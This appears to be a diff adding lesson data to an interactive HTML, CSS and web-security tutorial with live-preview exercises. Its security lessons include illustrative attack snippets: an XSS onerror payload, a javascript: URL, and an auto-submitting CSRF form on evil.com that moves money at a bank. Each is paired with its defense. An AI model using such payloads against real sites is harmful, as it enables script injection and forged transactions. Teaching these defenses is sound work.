+{id:'intro',part:'Part 1 — HTML',module:'Structure',title:'What is HTML?',
+ body:`<p><b>HTML</b> (HyperText Markup Language) is the skeleton of every web page — a tree of <b>elements</b> written as <b>tags</b>. CSS styles it; JavaScript makes it interactive. Here your code renders for real in the <b>Live Preview</b> (right edge).</p>`
+ +codeblock(`<h1>Hello, web</h1>\n<p>This is a paragraph.</p>`)
+ +`<p>Press <b>► Render in preview</b>. An element usually has an opening tag, content, and a closing tag: <code>&lt;p&gt;text&lt;/p&gt;</code>.</p>
+ <div class="note"><b>The tree:</b> elements nest inside elements — a <code>&lt;body&gt;</code> holds headings, paragraphs, images, and more, forming the document.</div>`,
+ exercise:{prompt:`Create an <code>&lt;h1&gt;</code> heading whose text is exactly <code>Hello</code>.`,starter:`<h1></h1>`,solution:`<h1>Hello</h1>`,hint:`Put the word Hello between <code>&lt;h1&gt;</code> and <code>&lt;/h1&gt;</code>.`,
+  test:function(doc){var h=q1(doc,'h1');return !!h && h.textContent.trim()==='Hello';}}},
+
+{id:'text',part:'Part 1 — HTML',module:'Content',title:'Text elements',
+ body:`<p>Headings <code>&lt;h1&gt;</code>–<code>&lt;h6&gt;</code>, paragraphs <code>&lt;p&gt;</code>, emphasis <code>&lt;strong&gt;</code> / <code>&lt;em&gt;</code>, line break <code>&lt;br&gt;</code>.</p>`
+ +codeblock(`<h2>Section title</h2>\n<p>A paragraph with <strong>bold</strong> and <em>italic</em> text.</p>\n<p>Line one<br>line two</p>`)
+ +`<div class="note"><b>Void elements</b> like <code>&lt;br&gt;</code> and <code>&lt;img&gt;</code> have no closing tag.</div>`,
+ exercise:{prompt:`Make a paragraph that contains the word <code>bold</code> inside a <code>&lt;strong&gt;</code> element.`,starter:`<p>This is </p>`,solution:`<p>This is <strong>bold</strong></p>`,hint:`<code>&lt;strong&gt;bold&lt;/strong&gt;</code> inside the <code>&lt;p&gt;</code>.`,
+  test:function(doc){var s=q1(doc,'p strong');return !!s && /bold/i.test(s.textContent);}}},
+
+{id:'links',part:'Part 1 — HTML',module:'Content',title:'Links',
+ body:`<p>The anchor <code>&lt;a&gt;</code> links to other pages via its <code>href</code> attribute.</p>`
+ +codeblock(`<a href="https://example.com">Visit example</a>`)
+ +`<div class="note warn"><b>Security:</b> when opening a link in a new tab (<code>target="_blank"</code>), add <code>rel="noopener"</code> so the new page can't reach back into yours via <code>window.opener</code>.</div>`,
+ exercise:{prompt:`Create a link whose text is <code>Docs</code> pointing to <code>https://developer.mozilla.org</code>.`,starter:`<a href=""></a>`,solution:`<a href="https://developer.mozilla.org">Docs</a>`,hint:`Set <code>href</code> and put <code>Docs</code> as the text.`,
+  test:function(doc){var a=q1(doc,'a');return !!a && /developer\.mozilla\.org/.test(a.getAttribute('href')||'') && a.textContent.trim()==='Docs';}}},
+
+{id:'images',part:'Part 1 — HTML',module:'Content',title:'Images',
+ body:`<p><code>&lt;img&gt;</code> embeds an image. <code>alt</code> text is required for accessibility and shows if the image fails.</p>`
+ +codeblock(`<img src="https://via.placeholder.com/120" alt="placeholder box" width="120">`)
+ +`<div class="note"><b>Always set <code>alt</code>.</b> Screen readers read it; search engines index it; it's the fallback when the file is missing.</div>`,
+ exercise:{prompt:`Add an <code>&lt;img&gt;</code> with any <code>src</code> and an <code>alt</code> of exactly <code>logo</code>.`,starter:`<img src="x" alt="">`,solution:`<img src="x" alt="logo">`,hint:`Set <code>alt="logo"</code>.`,
+  test:function(doc){var im=q1(doc,'img');return !!im && im.getAttribute('alt')==='logo';}}},
+
+{id:'lists',part:'Part 1 — HTML',module:'Content',title:'Lists',
+ body:`<p>Unordered <code>&lt;ul&gt;</code> (bullets) and ordered <code>&lt;ol&gt;</code> (numbers), each holding <code>&lt;li&gt;</code> items.</p>`
+ +codeblock(`<ul>\n  <li>Recon</li>\n  <li>Exploit</li>\n  <li>Report</li>\n</ul>`)
+ ,
+ exercise:{prompt:`Build a <code>&lt;ul&gt;</code> with exactly three <code>&lt;li&gt;</code> items (any text).`,starter:`<ul>\n  \n</ul>`,solution:`<ul><li>a</li><li>b</li><li>c</li></ul>`,hint:`Three <code>&lt;li&gt;...&lt;/li&gt;</code> inside the <code>&lt;ul&gt;</code>.`,
+  test:function(doc){var items=doc.querySelectorAll('ul li');return items.length===3;}}},
+
+{id:'forms',part:'Part 1 — HTML',module:'Content',title:'Forms & inputs',
+ body:`<p>Forms collect user input. Key pieces: <code>&lt;form&gt;</code>, <code>&lt;input&gt;</code>, <code>&lt;label&gt;</code>, <code>&lt;button&gt;</code>.</p>`
+ +codeblock(`<form>\n  <label>Email <input type="email" name="email"></label>\n  <button type="submit">Send</button>\n</form>`)
+ +`<div class="note warn"><b>Security:</b> client-side validation (e.g. <code>type="email"</code>, <code>required</code>) is UX only — <b>always</b> validate on the server too. The client can be bypassed.</div>`,
+ exercise:{prompt:`Create an <code>&lt;input&gt;</code> whose <code>type</code> is <code>password</code>.`,starter:`<input type="">`,solution:`<input type="password">`,hint:`<code>type="password"</code>`,
+  test:function(doc){var i=q1(doc,'input');return !!i && i.getAttribute('type')==='password';}}},
+
+{id:'semantic',part:'Part 1 — HTML',module:'Structure',title:'Semantic HTML',
+ body:`<p>Semantic tags describe <i>meaning</i>, not just appearance — better accessibility and SEO than endless <code>&lt;div&gt;</code>s.</p>`
+ +codeblock(`<header>Site title</header>\n<nav>Menu</nav>\n<main>\n  <article>Main content</article>\n</main>\n<footer>© 2026</footer>`)
+ +`<div class="note"><b>Prefer semantics:</b> <code>&lt;header&gt; &lt;nav&gt; &lt;main&gt; &lt;section&gt; &lt;article&gt; &lt;aside&gt; &lt;footer&gt;</code> over generic <code>&lt;div&gt;</code> where meaning exists.</div>`,
+ exercise:{prompt:`Add a <code>&lt;nav&gt;</code> element containing the text <code>Home</code>.`,starter:`<nav></nav>`,solution:`<nav>Home</nav>`,hint:`<code>&lt;nav&gt;Home&lt;/nav&gt;</code>`,
+  test:function(doc){var n=q1(doc,'nav');return !!n && /Home/.test(n.textContent);}}},
+
+{id:'css-intro',part:'Part 2 — CSS',module:'Styling basics',title:'CSS & selectors',
+ body:`<p><b>CSS</b> styles HTML. A rule = a <b>selector</b> + a block of <b>property: value</b> declarations. Put rules in a <code>&lt;style&gt;</code> tag (or external file).</p>`
+ +codeblock(`<style>\n  p { color: tomato; font-size: 18px; }\n  .highlight { background: gold; }\n  #main { border: 2px solid #333; }\n</style>\n<p class="highlight">Styled paragraph</p>`)
+ +`<div class="note"><b>Selectors:</b> <code>p</code> = by tag · <code>.name</code> = by class · <code>#id</code> = by id. IDs are most specific, then classes, then tags.</div>`,
+ exercise:{prompt:`Using a <code>&lt;style&gt;</code> rule, make every <code>&lt;p&gt;</code> have <code>color: red</code>. Include a paragraph.`,starter:`<style>\n  p { }\n</style>\n<p>Hello</p>`,solution:`<style>p{color:red;}</style>\n<p>Hello</p>`,hint:`<code>p { color: red; }</code>`,
+  test:function(doc,win){var p=q1(doc,'p');return !!p && win.getComputedStyle(p).color==='rgb(255, 0, 0)';}}},
+
+{id:'box-model',part:'Part 2 — CSS',module:'Styling basics',title:'The box model',
+ body:`<p>Every element is a box: <b>content</b> → <b>padding</b> → <b>border</b> → <b>margin</b> (inner to outer).</p>`
+ +codeblock(`<style>\n  .box {\n    padding: 16px;\n    border: 3px solid tomato;\n    margin: 12px;\n    background: #fff3e0;\n  }\n</style>\n<div class="box">A padded, bordered box</div>`)
+ +`<div class="note warn"><b>Tip:</b> set <code>box-sizing: border-box</code> so an element's <code>width</code> includes its padding and border — far more predictable layouts.</div>`,
+ exercise:{prompt:`Give a <code>&lt;div class="box"&gt;</code> a <code>padding</code> of <code>20px</code> via a style rule.`,starter:`<style>\n  .box { }\n</style>\n<div class="box">Hi</div>`,solution:`<style>.box{padding:20px;}</style>\n<div class="box">Hi</div>`,hint:`<code>.box { padding: 20px; }</code>`,
+  test:function(doc,win){var b=q1(doc,'.box');return !!b && win.getComputedStyle(b).paddingTop==='20px';}}},
+
+{id:'colors',part:'Part 2 — CSS',module:'Styling basics',title:'Colors, units & typography',
+ body:`<p>Colors: names (<code>tomato</code>), hex (<code>#e8551f</code>), <code>rgb()</code>, <code>hsl()</code>. Units: <code>px</code> (fixed), <code>rem</code>/<code>em</code> (relative), <code>%</code>, <code>vw/vh</code> (viewport).</p>`
+ +codeblock(`<style>\n  .t {\n    color: hsl(14, 90%, 52%);\n    font-family: system-ui, sans-serif;\n    font-size: 1.4rem;\n    font-weight: 700;\n    letter-spacing: .5px;\n  }\n</style>\n<p class="t">Typography matters</p>`)
+ ,
+ exercise:{prompt:`Make a <code>&lt;p&gt;</code> use <code>font-weight: bold</code> via a style rule.`,starter:`<style>\n  p { }\n</style>\n<p>Strong text</p>`,solution:`<style>p{font-weight:bold;}</style>\n<p>Strong text</p>`,hint:`<code>font-weight: bold;</code>`,
+  test:function(doc,win){var p=q1(doc,'p');if(!p)return false;var w=win.getComputedStyle(p).fontWeight;return w==='700'||w==='bold';}}},
+
+{id:'flexbox',part:'Part 3 — Layout',module:'Modern layout',title:'Flexbox',
+ body:`<p><b>Flexbox</b> lays items out along one axis with easy alignment — the everyday layout tool.</p>`
+ +codeblock(`<style>\n  .row {\n    display: flex;\n    gap: 10px;\n    justify-content: space-between;\n    align-items: center;\n  }\n  .row div { background: #ffe0cc; padding: 14px; }\n</style>\n<div class="row"><div>A</div><div>B</div><div>C</div></div>`)
+ +`<div class="note"><b>Keys:</b> <code>justify-content</code> aligns along the main axis, <code>align-items</code> along the cross axis, <code>gap</code> spaces items, <code>flex-direction</code> sets row/column.</div>`,
+ exercise:{prompt:`Make a <code>&lt;div class="row"&gt;</code> a flex container (<code>display: flex</code>).`,starter:`<style>\n  .row { }\n</style>\n<div class="row"><div>A</div><div>B</div></div>`,solution:`<style>.row{display:flex;}</style>\n<div class="row"><div>A</div><div>B</div></div>`,hint:`<code>.row { display: flex; }</code>`,
+  test:function(doc,win){var r=q1(doc,'.row');return !!r && win.getComputedStyle(r).display==='flex';}}},
+
+{id:'grid',part:'Part 3 — Layout',module:'Modern layout',title:'CSS Grid',
+ body:`<p><b>Grid</b> is two-dimensional layout — rows and columns together. <code>fr</code> units split free space.</p>`
+ +codeblock(`<style>\n  .grid {\n    display: grid;\n    grid-template-columns: 1fr 1fr 1fr;\n    gap: 10px;\n  }\n  .grid div { background: #ffe0cc; padding: 16px; text-align: center; }\n</style>\n<div class="grid"><div>1</div><div>2</div><div>3</div><div>4</div><div>5</div><div>6</div></div>`)
+ ,
+ exercise:{prompt:`Make a <code>&lt;div class="grid"&gt;</code> use <code>display: grid</code> with two columns (<code>grid-template-columns: 1fr 1fr</code>).`,starter:`<style>\n  .grid { }\n</style>\n<div class="grid"><div>1</div><div>2</div></div>`,solution:`<style>.grid{display:grid;grid-template-columns:1fr 1fr;}</style>\n<div class="grid"><div>1</div><div>2</div></div>`,hint:`<code>display:grid; grid-template-columns:1fr 1fr;</code>`,
+  test:function(doc,win){var g=q1(doc,'.grid');if(!g)return false;var cs=win.getComputedStyle(g);return cs.display==='grid' && cs.gridTemplateColumns.split(' ').length===2;}}},
+
+{id:'responsive',part:'Part 3 — Layout',module:'Modern layout',title:'Responsive design',
+ body:`<p>Media queries apply styles at different viewport sizes — the basis of mobile-friendly pages.</p>`
+ +codeblock(`<style>\n  .card { background:#ffe0cc; padding:20px; }\n  @media (max-width: 500px) {\n    .card { background: #ffccbc; font-size: 20px; }\n  }\n</style>\n<div class="card">Resize the preview — I change under 500px.</div>`)
+ +`<div class="note"><b>Mobile-first:</b> write base styles for small screens, then use <code>min-width</code> queries to enhance on larger ones.</div>`},
+
+{id:'sec-xss',part:'Part 4 — Web Security',module:'Injection',title:'HTML injection & XSS',
+ body:`<p>The core web vulnerability: untrusted input placed into the page as <b>markup</b> instead of <b>text</b> executes as code (Cross-Site Scripting).</p>
+ <h3>See it render as data vs markup</h3>
+ <p>Escaping converts <code>&lt; &gt; &amp; "</code> into entities so the browser shows them literally instead of parsing tags:</p>`
+ +codeblock(`<p>Escaped (safe): &lt;img src=x onerror=alert(1)&gt;</p>\n<p>The entities above display as text, not an image tag.</p>`)
+ +`<div class="note bad"><b>Rules:</b> render user input as <b>text</b> (entity-encode, or <code>textContent</code> in JS), never concatenate it into HTML. If you must allow HTML, sanitize with a vetted library (DOMPurify) and enforce a <b>Content-Security-Policy</b>.</div>`,
+ exercise:{prompt:`Write a paragraph that <b>displays</b> the literal text <code>&lt;b&gt;hi&lt;/b&gt;</code> (entity-encoded), so no bold is applied.`,starter:`<p></p>`,solution:`<p>&lt;b&gt;hi&lt;/b&gt;</p>`,hint:`Use entities: <code>&amp;lt;b&amp;gt;hi&amp;lt;/b&amp;gt;</code>.`,
+  test:function(doc){var p=q1(doc,'p');if(!p)return false;return p.textContent.replace(/\s/g,'')==='<b>hi</b>' && !q1(doc,'p b');}}},
+
+{id:'sec-attrs',part:'Part 4 — Web Security',module:'Dangerous markup',title:'Dangerous attributes & URLs',
+ body:`<p>Some attributes and URL schemes execute code when triggered:</p>
+ <ul>
+ <li><code>onerror</code>, <code>onload</code>, <code>onclick</code> … — inline event handlers run JS.</li>
+ <li><code>href="javascript:…"</code> — executes on click.</li>
+ <li><code>&lt;iframe&gt;</code>/<code>&lt;object&gt;</code> pointing at untrusted sources.</li>
+ </ul>
+ <div class="note bad"><b>Defenses:</b> strip inline <code>on*</code> handlers from user input; allowlist URL schemes (permit <code>http/https/mailto</code>, reject <code>javascript:</code>/<code>data:</code>); sandbox embedded frames; and let a CSP forbid inline script entirely.</div>
+ <p>Validate a URL scheme — practice the check:</p>`
+ +codeblock(`<style>.ok{color:green}.no{color:crimson}</style>\n<p id="out"></p>\n<!-- (illustrative) a real app would run this in JS:\n  function safeUrl(u){ return /^(https?:|mailto:)/i.test(u); }\n  safeUrl("javascript:alert(1)") -> false\n-->`)
+ ,
+ exercise:{prompt:`Add a link that opens in a new tab safely: <code>target="_blank"</code> plus <code>rel="noopener"</code> (href can be any https URL).`,starter:`<a href="https://example.com">Open</a>`,solution:`<a href="https://example.com" target="_blank" rel="noopener">Open</a>`,hint:`Add both <code>target="_blank"</code> and <code>rel="noopener"</code>.`,
+  test:function(doc){var a=q1(doc,'a');if(!a)return false;return a.getAttribute('target')==='_blank' && /noopener/.test(a.getAttribute('rel')||'');}}},
+
+{id:'sec-frame',part:'Part 4 — Web Security',module:'Framing',title:'Clickjacking & sandboxing',
+ body:`<p><b>Clickjacking</b> frames your site invisibly over a decoy so victims click things they can't see. <b>Defense:</b> stop your pages being framed.</p>
+ <ul>
+ <li>HTTP header <code>X-Frame-Options: DENY</code> (or <code>SAMEORIGIN</code>).</li>
+ <li>CSP <code>frame-ancestors 'none'</code> (the modern replacement).</li>
+ </ul>
+ <p>And when <i>you</i> embed untrusted content, sandbox it:</p>`
+ +codeblock(`<iframe src="about:blank"\n  sandbox="allow-scripts"\n  title="untrusted widget"\n  style="width:100%;height:60px;border:1px dashed #e8551f"></iframe>`)
+ +`<div class="note"><b><code>sandbox</code></b> drops all privileges by default; you add back only what's needed (<code>allow-scripts</code>, <code>allow-forms</code>…). Omitting <code>allow-same-origin</code> keeps the frame from reading your page.</div>`,
+ exercise:{prompt:`Add an <code>&lt;iframe&gt;</code> (any <code>src</code>) that carries a <code>sandbox</code> attribute.`,starter:`<iframe src="about:blank"></iframe>`,solution:`<iframe src="about:blank" sandbox=""></iframe>`,hint:`Add the <code>sandbox</code> attribute to the iframe.`,
+  test:function(doc){var f=q1(doc,'iframe');return !!f && f.hasAttribute('sandbox');}}},
+
+{id:'tables',part:'Part 1 — HTML',module:'Content',title:'Tables',
+ body:`<p>Tables show tabular data: <code>&lt;table&gt;</code> wraps rows <code>&lt;tr&gt;</code>, which hold header cells <code>&lt;th&gt;</code> and data cells <code>&lt;td&gt;</code>.</p>`
+ +codeblock(`<table border="1">\n  <tr><th>Port</th><th>Service</th></tr>\n  <tr><td>22</td><td>SSH</td></tr>\n  <tr><td>443</td><td>HTTPS</td></tr>\n</table>`)
+ +`<div class="note"><b>Tables are for data, not layout.</b> Using tables to position page elements is a long-dead anti-pattern — use CSS Flexbox/Grid for layout.</div>`,
+ exercise:{prompt:`Build a <code>&lt;table&gt;</code> with exactly two <code>&lt;tr&gt;</code> rows (any cells inside).`,starter:`<table>\n  \n</table>`,solution:`<table><tr><td>a</td></tr><tr><td>b</td></tr></table>`,hint:`Two <code>&lt;tr&gt;...&lt;/tr&gt;</code> inside the table.`,
+  test:function(doc){return doc.querySelectorAll('table tr').length===2;}}},
+
+{id:'selectors',part:'Part 2 — CSS',module:'Styling',title:'Selectors & specificity',
+ body:`<p>CSS rules target elements with <b>selectors</b>: by tag (<code>p</code>), by class (<code>.box</code>), or by id (<code>#main</code>). When rules conflict, <b>specificity</b> decides: id &gt; class &gt; tag, and inline styles beat them all.</p>`
+ +codeblock(`<style>\n  p { color: gray; }\n  .hi { color: green; }     /* class beats tag */\n  #star { color: crimson; } /* id beats class */\n</style>\n<p>gray</p>\n<p class="hi">green</p>\n<p id="star" class="hi">crimson</p>`)
+ +`<div class="note"><b>Keep specificity low.</b> Over-using <code>#id</code> rules and <code>!important</code> makes styles impossible to override later — favour classes.</div>`,
+ exercise:{prompt:`Make a paragraph with <code>class="hi"</code> appear <code>blue</code> using a <code>.hi</code> rule in a <code>&lt;style&gt;</code>.`,starter:`<style>\n  \n</style>\n<p class="hi">text</p>`,solution:`<style>.hi{color:blue;}</style><p class="hi">text</p>`,hint:`<code>.hi { color: blue; }</code>`,
+  test:function(doc,win){var el=doc.querySelector('.hi');if(!el)return false;var c=win.getComputedStyle(el).color;return c==='blue'||c==='rgb(0, 0, 255)';}}},
+
+{id:'position',part:'Part 2 — CSS',module:'Styling',title:'Positioning',
+ body:`<p>The <code>position</code> property controls how an element is placed: <code>static</code> (default), <code>relative</code> (offset from its normal spot), <code>absolute</code> (relative to the nearest positioned ancestor), <code>fixed</code> (relative to the viewport), and <code>sticky</code>. Use <code>top/left/right/bottom</code> and <code>z-index</code> to place and stack.</p>`
+ +codeblock(`<style>\n  .wrap { position: relative; height: 80px; border:1px solid #888; }\n  .badge { position: absolute; top: 8px; right: 8px; background: crimson; color:#fff; padding:2px 8px; }\n</style>\n<div class="wrap"><span class="badge">NEW</span></div>`)
+ +`<div class="note warn"><b>Security tie-in:</b> <code>position: absolute</code> + <code>opacity: 0</code> + a high <code>z-index</code> is exactly how <b>clickjacking</b> overlays an invisible button over a real one (see the Web Security part).</div>`,
+ exercise:{prompt:`Give an element with <code>class="box"</code> the style <code>position: absolute</code> via a <code>&lt;style&gt;</code> rule.`,starter:`<style>\n  \n</style>\n<div class="box">x</div>`,solution:`<style>.box{position:absolute;}</style><div class="box">x</div>`,hint:`<code>.box { position: absolute; }</code>`,
+  test:function(doc,win){var el=doc.querySelector('.box');return !!el && win.getComputedStyle(el).position==='absolute';}}},
+
+{id:'sec-csp',part:'Part 4 — Web Security',module:'Defense headers',title:'Content Security Policy',
+ body:`<p><b>CSP</b> is a response header that tells the browser which sources of script, style, and other content to trust — a powerful second line of defense against XSS. Even if an attacker injects a <code>&lt;script&gt;</code>, a strict CSP stops it from executing.</p>`
+ +staticblock(`Content-Security-Policy:\n  default-src 'self';\n  script-src 'self';          /* no inline JS, no external script */\n  object-src 'none';\n  base-uri 'self';\n\n<!-- With this CSP, an injected <script>alert(1)<\/script> or\n     <img onerror=...> is blocked by the browser, not executed. -->`,'html','illustrative')
+ +`<div class="note bad"><b>CSP is defense-in-depth, not a substitute for output encoding.</b> Avoid <code>'unsafe-inline'</code> / <code>'unsafe-eval'</code> (they defeat the point). Combine a strict CSP with proper escaping and you remove most of the XSS attack surface.</div>`},
+
+{id:'sec-https',part:'Part 4 — Web Security',module:'Transport & integrity',title:'HTTPS, mixed content & SRI',
+ body:`<p>Serving over <b>HTTPS</b> encrypts traffic, but two subtler issues remain:</p>
+ <ul><li><b>Mixed content:</b> an HTTPS page that loads a script over HTTP can be tampered with in transit — browsers block it, but it signals a real risk.</li>
+ <li><b>Third-party scripts:</b> a CDN you include could be compromised and serve malicious code to all your users (a supply-chain attack).</li></ul>
+ <p><b>Subresource Integrity (SRI)</b> pins a hash so the browser refuses a tampered file:</p>`
+ +staticblock(`<script src="https://cdn.example.com/lib.js"\n        integrity="sha384-oqVuAfXRKap7fdgcCY5uykM6+R9GqQ8K/uxy9rx7HNQlGYl1kPzQho1wx4JwY8wC"\n        crossorigin="anonymous"><\/script>\n<!-- If lib.js doesn't match the hash, the browser won't run it. -->`,'html','illustrative')
+ +`<div class="note"><b>Rules:</b> HTTPS everywhere (+ HSTS), never load resources over HTTP on a secure page, and add <code>integrity</code> hashes to third-party scripts/styles. These defend the transport and the supply chain.</div>`},
+
+{id:'sec-csrf',part:'Part 4 — Web Security',module:'Request forgery',title:'CSRF & link safety',
+ body:`<p><b>Cross-Site Request Forgery</b> tricks a logged-in user's browser into submitting a request they didn't intend — the browser helpfully attaches their cookies, so the server thinks it's genuine.</p>`
+ +staticblock(`<!-- On evil.com, auto-submitted while you're logged into your bank: -->\n<form action="https://bank.com/transfer" method="POST">\n  <input type="hidden" name="to" value="attacker">\n  <input type="hidden" name="amount" value="5000">\n</form>\n<script>document.forms[0].submit();<\/script>`,'html','illustrative')
+ +`<div class="note bad"><b>Defenses:</b> anti-CSRF tokens (a per-session secret the attacker can't guess), <code>SameSite=Lax/Strict</code> cookies, and checking the <code>Origin</code>/<code>Referer</code> header on state-changing requests. Also: on every <code>target="_blank"</code> link add <code>rel="noopener noreferrer"</code> to prevent <b>reverse tabnabbing</b>, and validate redirect URLs to avoid <b>open redirects</b> used in phishing.</div>`},
+
+{id:'cheatsheet',ref:true,part:'Reference',module:'Reference',title:'📘 Cheat sheet',
+ body:`<p>One-screen reference. Open the Live Preview and try any of these.</p>
+ <h2>HTML structure</h2>
+ <table class="tbl"><tr><th>Tag</th><th>Purpose</th></tr>
+ <tr><td><code>&lt;h1&gt;…&lt;h6&gt;</code></td><td>headings</td></tr>
+ <tr><td><code>&lt;p&gt; &lt;a&gt; &lt;img&gt;</code></td><td>text, link, image</td></tr>
+ <tr><td><code>&lt;ul&gt;/&lt;ol&gt;/&lt;li&gt;</code></td><td>lists</td></tr>
+ <tr><td><code>&lt;form&gt; &lt;input&gt; &lt;button&gt;</code></td><td>forms</td></tr>
+ <tr><td><code>&lt;header&gt;&lt;nav&gt;&lt;main&gt;&lt;footer&gt;</code></td><td>semantics</td></tr></table>
+ <h2>CSS selectors</h2>
+ <table class="tbl"><tr><th>Selector</th><th>Matches</th></tr>
+ <tr><td><code>p</code></td><td>by tag</td></tr>
+ <tr><td><code>.cls</code></td><td>by class</td></tr>
+ <tr><td><code>#id</code></td><td>by id (most specific)</td></tr></table>
+ <h2>Layout</h2>
+ <table class="tbl"><tr><th>Property</th><th>Does</th></tr>
+ <tr><td><code>display:flex</code></td><td>1-D flexible row/column</td></tr>
+ <tr><td><code>display:grid</code></td><td>2-D rows + columns</td></tr>
+ <tr><td><code>box-sizing:border-box</code></td><td>width includes padding+border</td></tr>
+ <tr><td><code>@media (max-width:…)</code></td><td>responsive breakpoints</td></tr></table>
+ <h2>Security quick rules</h2>
+ <table class="tbl"><tr><th>Do</th><th>Not</th></tr>
+ <tr><td>entity-encode user text</td><td>inject it as raw HTML</td></tr>
+ <tr><td>allowlist <code>http/https/mailto</code></td><td>allow <code>javascript:</code> hrefs</td></tr>
+ <tr><td><code>rel="noopener"</code> on <code>_blank</code></td><td>bare <code>target="_blank"</code></td></tr>
+ <tr><td><code>sandbox</code> untrusted iframes</td><td>frame untrusted content freely</td></tr>
+ <tr><td>CSP + <code>frame-ancestors</code></td><td>rely on client checks alone</td></tr></table>`},
+
+{id:'quiz',part:'Reference',module:'Assessment',title:'🎯 Quiz',
+ body:`<p>Shuffled questions across HTML/CSS and web security, Easy → Impossible. Each must be answered correctly to advance; your <b>first-try</b> score is tracked.</p><div id="quizbox"></div>`,
+ onRender:function(){buildQuizSeq();renderQuizStep();}}
+];
+
+/* ---------- boot ---------- */
+loadDone();renderSide();renderQuick();updateProgress();go(0);renderConsole();
+</script>
+</body>
+</html>
